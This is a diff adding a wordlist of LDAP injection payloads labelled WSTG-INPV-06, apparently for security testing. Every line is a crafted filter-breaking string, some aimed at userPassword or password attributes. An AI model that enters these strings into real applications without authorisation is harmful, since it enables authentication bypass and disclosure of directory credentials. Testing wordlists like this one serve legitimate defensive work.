@@ -1,0 +1,16 @@
+# LDAP Injection Payloads - WSTG-INPV-06
+*
+)(cn=*
+*))(|(cn=*
+*))%00
+*()|%26'
+*()|&'
+admin*)((|userPassword=*)
+*)(uid=*))(|(uid=*
+*)(|(objectclass=*)
+)(objectClass=*
+*(objectclass=*)
+*)(|(password=*)
+admin)(&)
+*()|%26'
+*()|&'admin*
